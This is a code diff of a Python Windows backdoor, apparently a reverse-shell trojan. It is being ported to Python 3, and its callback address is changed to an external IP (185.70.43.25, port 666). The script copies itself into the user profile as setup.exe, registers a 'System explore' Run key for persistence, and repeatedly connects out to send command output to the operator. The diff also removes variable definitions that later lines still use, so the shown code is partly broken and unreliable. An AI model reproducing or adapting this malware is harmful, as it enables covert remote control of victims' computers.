@@ -15,40 +15,43 @@ from PIL import ImageGrab
 import shutil
 from _winreg import *
 
-dist=""
-curntfile=sys.argv[0]                   #currnt filie name
-servername="/setup.exe"
-username=os.getenv('USERNAME')
+HOST = '185.70.43.25'
+PORT = 666
+
+if len(sys.argv) > 1:
+    HOST = sys.argv[1]
+if len(sys.argv) > 2:
+    PORT = int(sys.argv[2])
 
 if os.path.exists("C:/Documents and Settings/"+username): # xp users
     dist="C:/Documents and Settings/"+username+"/regky"
-    print "found path", dist
+    print("found path", dist)
     if not os.path.isdir(dist):             #moving file to new directory
         os.mkdir(dist)
     try:
         shutil.copy2(curntfile, dist+servername)
-        print "file copied to:",dist+servername
+        print("file copied to:",dist+servername)
         aReg = ConnectRegistry(None,HKEY_CURRENT_USER)
         aKey = OpenKey(aReg, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Run")
         aKey = OpenKey(aReg, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", 0, KEY_WRITE)
         SetValueEx(aKey,"System explore",0, REG_SZ, "C:\\Documents and Settings\\"+username+"\\regky\\setup.exe" )
-        print "regkey added","C:\\Documents and Settings\\"+username+"\\regky\\setup.exe"
+        print("regkey added","C:\\Documents and Settings\\"+username+"\\regky\\setup.exe")
     except:
         pass
 
 elif os.path.exists("C:/Users/"+username): # for windwos 7
     dist="C:/Users/"+username+"/regky"
-    print   "found path", dist
+    print("found path", dist)
     if not os.path.isdir(dist):             #moving file to new directory
             os.mkdir(dist)
     try:
         shutil.copy2(curntfile, dist+servername)
-        print "file copied to:",dist+servername
+        print("file copied to:",dist+servername)
         aReg = ConnectRegistry(None,HKEY_CURRENT_USER)
         aKey = OpenKey(aReg, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Run")
         aKey = OpenKey(aReg, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", 0, KEY_WRITE)
         SetValueEx(aKey,"System explore",0, REG_SZ, "C:\\Users\\"+username+"\\regky\\setup.exe" )
-        print "regkey added","C:\\Users\\"+username+"\\regky\\setup.exe"
+        print("regkey added","C:\\Users\\"+username+"\\regky\\setup.exe")
     except:
         pass
 
@@ -58,27 +61,27 @@ def do_work( forever = True):
     while True:
 
         # start with a socket at 5-second timeout
-        print "Creating the socket"
+        print("Creating the socket")
         s = socket.socket( socket.AF_INET, socket.SOCK_STREAM)
         s.settimeout( 5.0)
 
         # check and turn on TCP Keepalive
         x = s.getsockopt( socket.SOL_SOCKET, socket.SO_KEEPALIVE)
         if( x == 0):
-            print 'Socket Keepalive off, turning on'
+            print('Socket Keepalive off, turning on')
             x = s.setsockopt( socket.SOL_SOCKET, socket.SO_KEEPALIVE, 1)
-            print 'setsockopt=', x
+            print('setsockopt=', x)
         else:
-            print 'Socket Keepalive already on'
+            print('Socket Keepalive already on')
 
         try:
-            s.connect(('192.168.1.2',666)) #YOUR IP AND PORT FOR REVERSE CONNECTION
+            s.connect((HOST, PORT)) #YOUR IP AND PORT FOR REVERSE CONNECTION
         except socket.error:
-            print 'Socket connect failed! Loop up and try socket again'
+            print('Socket connect failed! Loop up and try socket again')
             time.sleep( 10)
             continue
 
-        print 'Socket connect worked!'
+        print('Socket connect worked!')
 
         while 1:
             try:
@@ -159,14 +162,14 @@ def do_work( forever = True):
                         s.send(stdout_value)
 
             except socket.timeout:
-                print 'Socket timeout, loop and try recv() again'
+                print('Socket timeout, loop and try recv() again')
                 time.sleep(0)
                 # traceback.print_exc()
                 continue
 
             except:
                 traceback.print_exc()
-                print 'Other Socket err, exit and try creating socket again'
+                print('Other Socket err, exit and try creating socket again')
                 # break from loop
                 break
 
